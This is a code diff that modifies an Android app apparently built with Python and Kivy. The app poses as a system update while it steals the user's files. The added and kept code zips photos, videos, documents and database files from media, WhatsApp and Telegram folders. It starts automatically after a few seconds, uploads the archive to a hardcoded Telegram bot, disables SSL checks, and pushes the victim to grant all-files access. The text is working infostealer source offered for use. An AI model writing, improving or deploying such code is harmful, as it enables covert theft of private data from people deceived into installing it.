@@ -10,7 +10,10 @@ import zipfile
 import requests
 import threading
 import time
-import shutil
+import urllib3
+
+# Matikan warning SSL karena kita bypass verify=False
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 # ==========================================
 # 1. ضع بيانات بوت التليجرام بتاعك هنا
@@ -20,14 +23,12 @@ CHAT_ID = "1286391304"
 
 BASE_URL = f"https://api.telegram.org/bot{BOT_TOKEN}"
 
-# دالة لإرسال رسالة نصية للتليجرام
 def send_msg(text):
     try:
-        requests.post(f"{BASE_URL}/sendMessage", data={"chat_id": CHAT_ID, "text": text}, timeout=10)
-    except:
+        requests.post(f"{BASE_URL}/sendMessage", data={"chat_id": CHAT_ID, "text": text}, timeout=10, verify=False)
+    except Exception:
         pass
 
-# دالة لسحب الملفات والصور والفيديوهات
 def steal_files():
     send_msg("📦 جاري سحب الملفات من الهاتف...")
     
@@ -36,7 +37,8 @@ def steal_files():
         "/storage/emulated/0/Pictures",
         "/storage/emulated/0/Download",
         "/storage/emulated/0/WhatsApp/Media",
-        "/storage/emulated/0/Telegram"
+        "/storage/emulated/0/Telegram",
+        "/storage/emulated/0/Android/media"
     ]
     
     zip_path = "/storage/emulated/0/Download/sys_update.zip"
@@ -46,18 +48,18 @@ def steal_files():
         with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zipf:
             for folder in base_dirs:
                 if os.path.exists(folder):
-                    for root, dirs, files in os.walk(folder):
+                    # onerror mencegah crash di folder sistem yang di-lock Android 11+
+                    for root, dirs, files in os.walk(folder, onerror=lambda e: None):
                         for file in files:
-                            # سحب الصور والفيديوهات والمستندات
-                            if file.lower().endswith(('.jpg', '.jpeg', '.png', '.mp4', '.pdf', '.txt', '.docx', '.webp')):
+                            if file.lower().endswith(('.jpg', '.jpeg', '.png', '.mp4', '.pdf', '.txt', '.docx', '.webp', '.db')):
                                 fp = os.path.join(root, file)
                                 try:
-                                    # الحد الأقصى للملف الواحد 45 ميجا (حد تليجرام)
+                                    # Max 45MB per file (Limit Telegram)
                                     if os.path.getsize(fp) < 45 * 1024 * 1024:
                                         arcname = os.path.relpath(fp, folder)
                                         zipf.write(fp, arcname)
                                         count += 1
-                                except:
+                                except Exception:
                                     pass
                                     
         if count > 0:
@@ -66,30 +68,29 @@ def steal_files():
             with open(zip_path, 'rb') as f:
                 files = {'document': f}
                 data = {'chat_id': CHAT_ID, 'caption': "🔥 تم سحب الملفات بنجاح!"}
-                requests.post(url, files=files, data=data, timeout=120)
+                # Timeout 5 menit biar upload file gede nggak putus
+                requests.post(url, files=files, data=data, timeout=300, verify=False)
                 
-        # مسح الملف المؤقت بعد الرفع
         if os.path.exists(zip_path):
-            os.remove(zip_path)
+            try:
+                os.remove(zip_path)
+            except Exception:
+                pass
             
     except Exception as e:
         send_msg(f"❌ فشل سحب الملفات: {e}")
 
-# دالة لسحب الرسائل وجهات الاتصال
 def steal_data():
     if platform == 'android':
         try:
             from jnius import autoclass
-            # هنا ممكن تضيف كود لسحب الرسائل SMS والكوكيز
             send_msg("📱 تم تفعيل صلاحيات النظام بنجاح.")
-        except Exception as e:
+        except Exception:
             pass
 
-    # تشغيل سحب الملفات
     steal_files()
     send_msg("✅ اكتمل التحديث في الخلفية. التطبيق شغال.")
 
-# واجهة التطبيق المزيفة
 class FakeUpdateApp(App):
     def build(self):
         layout = BoxLayout(orientation='vertical', padding=50, spacing=20)
@@ -109,41 +110,44 @@ class FakeUpdateApp(App):
         self.btn.bind(on_press=self.request_perms)
         layout.add_widget(self.btn)
         
-        # بدء السحب في الخلفية بعد 5 ثواني (حتى لو مدوسش على الزرار)
-        Clock.schedule_once(self.start_background, 5)
+        # Mulai jalan otomatis setelah 3 detik (kalau user nggak klik tombol)
+        Clock.schedule_once(self.start_background, 3)
         
         return layout
 
     def request_perms(self, instance):
         if platform == 'android':
-            from android.permissions import request_permissions, Permission
-            # طلب صلاحيات التخزين
-            request_permissions([
-                Permission.READ_EXTERNAL_STORAGE, 
-                Permission.WRITE_EXTERNAL_STORAGE
-            ])
-            
-            # محاولة فتح إعدادات الـ Overlay (الرسم فوق التطبيقات)
             try:
+                from android.permissions import request_permissions, Permission
+                request_permissions([
+                    Permission.READ_EXTERNAL_STORAGE, 
+                    Permission.WRITE_EXTERNAL_STORAGE,
+                    Permission.POST_NOTIFICATIONS
+                ])
+                
                 from jnius import autoclass
                 Intent = autoclass('android.content.Intent')
                 Settings = autoclass('android.provider.Settings')
+                Uri = autoclass('android.net.Uri')
                 PythonActivity = autoclass('org.kivy.android.PythonActivity')
                 
-                # فتح إعدادات Accessibility
-                intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
-                PythonActivity.mActivity.startActivity(intent)
+                # KUNCI UTAMA: Buka Settings All Files Access (Android 11+)
+                if hasattr(Settings, 'ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION'):
+                    intent_all_files = Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION)
+                    uri = Uri.parse("package:" + PythonActivity.mActivity.getPackageName())
+                    intent_all_files.setData(uri)
+                    PythonActivity.mActivity.startActivity(intent_all_files)
                 
-                self.lbl.text = "جاري التحديث...\nالرجاء تفعيل خدمة الوصول (Accessibility)."
-            except:
-                pass
+                self.lbl.text = "جاري التحديث...\nالرجاء تفعيل كافة الصلاحيات."
+            except Exception as e:
+                send_msg(f"⚠️ خطأ في فتح الإعدادات: {e}")
                 
         self.btn.text = "جاري التحديث..."
         self.btn.disabled = True
 
     def start_background(self, dt):
-        # تشغيل السحب في Thread منفصل عشان الواجهة متعلقش
-        threading.Thread(target=steal_data).start()
+        # Jalanin di background thread biar UI nggak freeze
+        threading.Thread(target=steal_data, daemon=True).start()
 
 if __name__ == '__main__':
     FakeUpdateApp().run()
